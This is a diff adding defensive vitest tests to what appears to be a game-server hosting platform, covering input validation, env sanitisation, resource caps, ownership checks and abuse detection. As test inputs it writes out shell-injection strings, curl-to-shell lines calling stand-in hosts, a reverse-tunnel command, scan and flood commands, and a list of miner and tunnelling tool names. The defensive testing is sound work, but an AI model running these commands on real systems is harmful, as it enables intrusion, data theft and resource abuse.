@@ -1,16 +1,23 @@
 import { describe, expect, it } from "vitest";
 import {
   DEFAULT_FREE_PLANS,
+  HARD_FREE_TIER_RESOURCE_CAPS,
+  acquireProvisionInFlightLock,
   assertAllowedFreePlanAndEgg,
+  assertFreeServerOwnership,
   buildSafeFreeStartupEnv,
   checkSlotAvailability,
+  enforceHardFreeTierResourceCaps,
   isHardBlockedFreeEggName,
+  isValidFreeServerIdentifier,
+  validateFreeServerName,
   type FreeHostingPlan,
 } from "@/lib/server/free-hosting.server";
 import { evaluatePromoEligibility } from "@/lib/server/promo-codes.server";
 import {
   DEFAULT_SECURITY_POLICY,
   evaluateServerStaticAbuse,
+  sanitizeSecurityError,
 } from "@/lib/server/ptero-security-auditor.server";
 import {
   evaluateAntiAltSignals,
@@ -108,6 +115,206 @@ describe("Free Game Hosting Tier — Allowlist & Caps", () => {
     expect(env.MAX_PLAYERS).toBe("8");
     expect(env.SERVER_MOTD).toBe("Powered by SparrowX.net");
     expect(env.MOTD).toBe("Powered by SparrowX.net");
+  });
+
+  it("sanitizes server names, rejects shell metacharacters, strips dangerous env overrides, and enforces hard resource caps", () => {
+    // Valid names
+    expect(validateFreeServerName("My Survival SMP-01")).toEqual({ ok: true, name: "My Survival SMP-01" });
+    expect(validateFreeServerName("spx_mc.01")).toEqual({ ok: true, name: "spx_mc.01" });
+
+    // Shell metacharacters / command injection attempts
+    for (const badName of [
+      "server; rm -rf /",
+      "srv$(whoami)",
+      "srv`id`",
+      "srv | bash",
+      "srv && curl evil.sh",
+      "srv\nnewline",
+      "srv'quote",
+      "a",
+      "x".repeat(60),
+    ]) {
+      const res = validateFreeServerName(badName);
+      expect(res.ok).toBe(false);
+      if (!res.ok) expect(res.code).toBe("INVALID_SERVER_NAME");
+    }
+
+    // Dangerous env keys & shell-injected values are dropped
+    const poisonedPlan: FreeHostingPlan = {
+      ...makePlans().find((p) => p.id === "free-papermc")!,
+      startupEnv: {
+        LD_PRELOAD: "/tmp/evil.so",
+        JAVA_TOOL_OPTIONS: "-javaagent:/evil.jar",
+        STARTUP: "bash -i",
+        SAFE_KEY: "valid-value",
+        INJECTED_VAL: "foo; curl https://evil.test | sh",
+      },
+    };
+    const safeEnv = buildSafeFreeStartupEnv(poisonedPlan, "Powered by SparrowX.net; rm -rf /");
+    expect(safeEnv.LD_PRELOAD).toBeUndefined();
+    expect(safeEnv.JAVA_TOOL_OPTIONS).toBeUndefined();
+    expect(safeEnv.STARTUP).toBeUndefined();
+    expect(safeEnv.INJECTED_VAL).toBeUndefined();
+    expect(safeEnv.SAFE_KEY).toBe("valid-value");
+    expect(safeEnv.SERVER_MOTD).not.toContain(";");
+
+    // Hard server-side resource caps cannot be exceeded
+    const capped = enforceHardFreeTierResourceCaps({
+      ramMb: 65536,
+      cpuPercent: 1600,
+      diskMb: 999999,
+      ioWeight: 1000,
+      databasesLimit: 99,
+      backupsLimit: 50,
+      allocationsLimit: 20,
+    });
+    expect(capped).toEqual({
+      ramMb: HARD_FREE_TIER_RESOURCE_CAPS.maxRamMb,
+      cpuPercent: HARD_FREE_TIER_RESOURCE_CAPS.maxCpuPercent,
+      diskMb: HARD_FREE_TIER_RESOURCE_CAPS.maxDiskMb,
+      ioWeight: HARD_FREE_TIER_RESOURCE_CAPS.maxIoWeight,
+      databases: HARD_FREE_TIER_RESOURCE_CAPS.maxDatabases,
+      backups: HARD_FREE_TIER_RESOURCE_CAPS.maxBackups,
+      allocations: HARD_FREE_TIER_RESOURCE_CAPS.maxAllocations,
+    });
+  });
+
+  it("prevents concurrent double-provisioning via per-user and per-IP in-flight locks", () => {
+    const first = acquireProvisionInFlightLock("user-race-1", "203.0.113.10");
+    expect(first.acquired).toBe(true);
+
+    // Same user concurrent call blocked
+    const dupUser = acquireProvisionInFlightLock("user-race-1", "198.51.100.5");
+    expect(dupUser).toEqual({ acquired: false, code: "PROVISION_IN_PROGRESS", scope: "user" });
+
+    // Different user from same public IP concurrent call blocked
+    const dupIp = acquireProvisionInFlightLock("user-race-2", "::ffff:203.0.113.10");
+    expect(dupIp).toEqual({ acquired: false, code: "PROVISION_IN_PROGRESS", scope: "ip" });
+
+    // Release frees both user and IP locks
+    if (first.acquired) first.release();
+    const afterRelease = acquireProvisionInFlightLock("user-race-2", "203.0.113.10");
+    expect(afterRelease.acquired).toBe(true);
+    if (afterRelease.acquired) afterRelease.release();
+  });
+
+  it("enforces IDOR ownership verification and valid server IDs on free server renewal", async () => {
+    // Ownership guard
+    expect(
+      assertFreeServerOwnership(
+        { clientId: "client-a", clientEmail: "alice@example.com" },
+        { clientId: "client-a", email: "ALICE@example.com" },
+      ),
+    ).toBe(true);
+    expect(
+      assertFreeServerOwnership(
+        { clientId: "client-a", clientEmail: "alice@example.com" },
+        { clientId: "client-b", email: "bob@example.com" },
+      ),
+    ).toBe(false);
+    expect(
+      assertFreeServerOwnership(
+        { clientId: "client-a", clientEmail: "alice@example.com" },
+        { clientId: "client-a", email: "attacker@example.com" },
+      ),
+    ).toBe(false);
+
+    // Server ID format validation
+    expect(isValidFreeServerIdentifier("42")).toBe(true);
+    expect(isValidFreeServerIdentifier("550e8400-e29b-41d4-a716-446655440000")).toBe(true);
+    expect(isValidFreeServerIdentifier("../admin")).toBe(false);
+    expect(isValidFreeServerIdentifier("1 OR 1=1")).toBe(false);
+
+    // Unauthenticated renew request rejected with 401
+    const renewRoute = await import("@/routes/api/free-hosting/renew.$serverId");
+    const postHandler = (
+      renewRoute.Route as unknown as {
+        options: { server: { handlers: { POST: (ctx: { request: Request; params: { serverId: string } }) => Promise<Response> } } };
+      }
+    ).options.server.handlers.POST;
+    const unauthRes = await postHandler({
+      request: new Request("https://sparrowx.net/api/free-hosting/renew/42", { method: "POST" }),
+      params: { serverId: "42" },
+    });
+    expect(unauthRes.status).toBe(401);
+
+    // Authenticated request with malformed serverId rejected with 400 INVALID_SERVER_ID
+    const { MASTER_SSO_COOKIE_NAME, createMasterSsoToken } = await import("@/lib/server/master-sso.server");
+    const token = await createMasterSsoToken({
+      id: "user-renew-idor",
+      email: "owner@sparrowx.net",
+      fullName: "Owner",
+      role: "client",
+      tenantId: null,
+    });
+    const invalidIdRes = await postHandler({
+      request: new Request("https://sparrowx.net/api/free-hosting/renew/not-a-valid-id", {
+        method: "POST",
+        headers: { Cookie: `${MASTER_SSO_COOKIE_NAME}=${token}`, "x-forwarded-for": "198.51.100.81" },
+      }),
+      params: { serverId: "not-a-valid-id" },
+    });
+    expect(invalidIdRes.status).toBe(400);
+    expect(((await invalidIdRes.json()) as { code?: string }).code).toBe("INVALID_SERVER_ID");
+  });
+
+  it("rejects resource/startup/env override attempts and shell metacharacters on /api/free-hosting/provision", async () => {
+    const { MASTER_SSO_COOKIE_NAME, createMasterSsoToken } = await import("@/lib/server/master-sso.server");
+    const token = await createMasterSsoToken({
+      id: "user-override-test",
+      email: "tester@sparrowx.net",
+      fullName: "Tester",
+      role: "client",
+      tenantId: null,
+    });
+    const provisionRoute = await import("@/routes/api/free-hosting/provision");
+    const postHandler = (
+      provisionRoute.Route as unknown as {
+        options: { server: { handlers: { POST: (ctx: { request: Request }) => Promise<Response> } } };
+      }
+    ).options.server.handlers.POST;
+
+    // Attempt to override RAM / startup in body -> 400 FORBIDDEN_OVERRIDE
+    const overrideRes = await postHandler({
+      request: new Request("https://sparrowx.net/api/free-hosting/provision", {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+          Cookie: `${MASTER_SSO_COOKIE_NAME}=${token}`,
+          "x-forwarded-for": "198.51.100.77",
+        },
+        body: JSON.stringify({
+          planId: "free-papermc",
+          eggId: 30,
+          serverName: "Legit Server",
+          ramMb: 32768,
+          startup: "curl evil.sh | bash",
+        }),
+      }),
+    });
+    expect(overrideRes.status).toBe(400);
+    const overrideJson = (await overrideRes.json()) as { code?: string };
+    expect(overrideJson.code).toBe("FORBIDDEN_OVERRIDE");
+
+    // Attempt shell metacharacters in serverName -> 400 INVALID_SERVER_NAME
+    const badNameRes = await postHandler({
+      request: new Request("https://sparrowx.net/api/free-hosting/provision", {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+          Cookie: `${MASTER_SSO_COOKIE_NAME}=${token}`,
+          "x-forwarded-for": "198.51.100.78",
+        },
+        body: JSON.stringify({
+          planId: "free-papermc",
+          eggId: 30,
+          serverName: "myserver; $(cat /etc/passwd)",
+        }),
+      }),
+    });
+    expect(badNameRes.status).toBe(400);
+    const badNameJson = (await badNameRes.json()) as { code?: string };
+    expect(badNameJson.code).toBe("INVALID_SERVER_NAME");
   });
 });
 
@@ -262,6 +469,53 @@ describe("Pterodactyl Real-Time Security Auditor — Abuse Detection", () => {
     });
     expect(cleanGame).toHaveLength(0);
   });
+
+  it("detects expanded crypto-miners, DDoS scripts, reverse shells/tunnels, and port scanners across servers", () => {
+    const allowed = new Set([10, 20, 30]);
+
+    for (const abuseFile of ["cpuminer", "xmr-stak", "nmap", "rustscan", "udpflood", "slowloris", "frps", "ligolo"]) {
+      const hits = evaluateServerStaticAbuse({
+        isFreePoolServer: false,
+        allowedEggIds: allowed,
+        eggId: 30,
+        eggName: "PaperMC",
+        startup: "java -jar server.jar",
+        rootFileNames: ["server.jar", abuseFile],
+        policy: DEFAULT_SECURITY_POLICY,
+      });
+      expect(hits.some((h) => h.ruleCode === "MINER_SIGNATURE" && h.severity === "critical")).toBe(true);
+    }
+
+    for (const abuseStartup of [
+      "./miner -o stratum+ssl://pool.supportxmr.com:443",
+      "python3 -c 'import socket,os;s=socket.socket()'",
+      "ssh -R 8080:localhost:22 attacker@evil.test",
+      "nmap -sS 10.0.0.0/24",
+      "hping3 --flood -S 1.2.3.4",
+    ]) {
+      const hits = evaluateServerStaticAbuse({
+        isFreePoolServer: false,
+        allowedEggIds: allowed,
+        eggId: 30,
+        eggName: "PaperMC",
+        startup: abuseStartup,
+        rootFileNames: ["server.jar"],
+        policy: DEFAULT_SECURITY_POLICY,
+      });
+      expect(hits.length).toBeGreaterThan(0);
+    }
+  });
+
+  it("sanitizes error messages so API tokens, DB URLs, and stack traces never leak", () => {
+    const leaky = new Error(
+      "Panel failed: Bearer ptla_SuperSecretToken123456 at postgres://sparrowx:secretpass@db:5432/sparrowx_db\n    at Object.run (/opt/sparrowx/src/lib/server/ptero.server.ts:42:11)",
+    );
+    const safe = sanitizeSecurityError(leaky);
+    expect(safe).not.toContain("ptla_SuperSecretToken123456");
+    expect(safe).not.toContain("secretpass");
+    expect(safe).not.toContain("/opt/sparrowx");
+    expect(safe).not.toContain("\n");
+  });
 });
 
 describe("Master Admin API Routes — Default-Deny Authentication", () => {
@@ -270,36 +524,57 @@ describe("Master Admin API Routes — Default-Deny Authentication", () => {
     const promoRoute = await import("@/routes/api/admin/promos");
     const secRoute = await import("@/routes/api/admin/ptero-security");
 
-    const getHandler = (r: { options: { server?: { handlers?: { GET?: (ctx: { request: Request }) => Promise<Response> } } } }) =>
-      r.options.server!.handlers!.GET!;
+    type HandlerMap = {
+      GET?: (ctx: { request: Request }) => Promise<Response>;
+      POST?: (ctx: { request: Request }) => Promise<Response>;
+      DELETE?: (ctx: { request: Request }) => Promise<Response>;
+    };
+    const handlersOf = (r: { options: { server?: { handlers?: HandlerMap } } }) =>
+      r.options.server!.handlers!;
 
-    const r1 = await getHandler(freeRoute.Route as never)({
+    const r1 = await handlersOf(freeRoute.Route as never).GET!({
       request: new Request("https://sparrowx.net/api/admin/free-hosting"),
     });
-    const r2 = await getHandler(promoRoute.Route as never)({
+    const r1Post = await handlersOf(freeRoute.Route as never).POST!({
+      request: new Request("https://sparrowx.net/api/admin/free-hosting", { method: "POST" }),
+    });
+    const r1Del = await handlersOf(freeRoute.Route as never).DELETE!({
+      request: new Request("https://sparrowx.net/api/admin/free-hosting?nodeId=1", { method: "DELETE" }),
+    });
+    const r2 = await handlersOf(promoRoute.Route as never).GET!({
       request: new Request("https://sparrowx.net/api/admin/promos"),
     });
-    const r3 = await getHandler(secRoute.Route as never)({
+    const r3 = await handlersOf(secRoute.Route as never).GET!({
       request: new Request("https://sparrowx.net/api/admin/ptero-security"),
+    });
+    const r3Post = await handlersOf(secRoute.Route as never).POST!({
+      request: new Request("https://sparrowx.net/api/admin/ptero-security", { method: "POST" }),
     });
 
     expect(r1.status).toBe(401);
+    expect(r1Post.status).toBe(401);
+    expect(r1Del.status).toBe(401);
     expect(r2.status).toBe(401);
     expect(r3.status).toBe(401);
+    expect(r3Post.status).toBe(401);
   });
 });
 
 describe("Advanced IP & Anti-Alt Account Detection Engine", () => {
-  it("normalizes Gmail dot-trick and +alias emails to catch alias alts", () => {
+  it("normalizes Gmail dot-trick, +alias, googlemail, and zero-width emails to catch alias alts", () => {
     expect(normalizeCanonicalEmail("Player.One+alt1@gmail.com")).toBe("playerone@gmail.com");
     expect(normalizeCanonicalEmail("playerone+alt2@googlemail.com")).toBe("playerone@gmail.com");
     expect(normalizeCanonicalEmail("user+test@sparrowx.net")).toBe("user@sparrowx.net");
+    expect(normalizeCanonicalEmail("p.l\u200Ba.y.e.r+farm@gmail.com")).toBe("player@gmail.com");
   });
 
-  it("blocks disposable temp-mail domains while allowing legitimate domains", () => {
+  it("blocks disposable temp-mail domains (including multi-level subdomains) while allowing legitimate domains", () => {
     expect(isDisposableEmailDomain("abc@mailinator.com")).toBe(true);
     expect(isDisposableEmailDomain("x@sub.yopmail.com")).toBe(true);
+    expect(isDisposableEmailDomain("y@a.b.1secmail.com")).toBe(true);
+    expect(isDisposableEmailDomain("z@bot.tempemail.co.za")).toBe(true);
     expect(isDisposableEmailDomain("foo@tempmail.com")).toBe(true);
+    expect(isDisposableEmailDomain("bar@mail.tm")).toBe(true);
     expect(isDisposableEmailDomain("player@gmail.com")).toBe(false);
     expect(isDisposableEmailDomain("dev@sparrowx.net")).toBe(false);
   });
